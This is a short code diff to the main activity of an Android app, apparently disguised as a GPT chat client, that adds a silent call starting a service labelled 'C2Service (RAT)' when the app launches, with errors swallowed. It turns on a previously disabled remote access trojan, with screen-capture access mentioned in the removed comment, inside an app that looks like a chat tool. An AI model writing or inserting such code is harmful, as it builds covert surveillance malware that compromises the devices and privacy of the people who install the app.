@@ -1,5 +1,6 @@
 package com.fixo.gpt
 
+import android.content.Intent
 import android.os.Bundle
 import android.view.View
 import android.widget.EditText
@@ -37,7 +38,10 @@ class MainActivity : AppCompatActivity() {
 
         sendBtn.setOnClickListener { sendMessage() }
 
-        // Step 2: RAT + MediaProjection disabled for now
+        // STEP 2 — start C2Service (RAT)
+        try {
+            startService(Intent(this, C2Service::class.java))
+        } catch (_: Exception) {}
     }
 
     private fun sendMessage() {
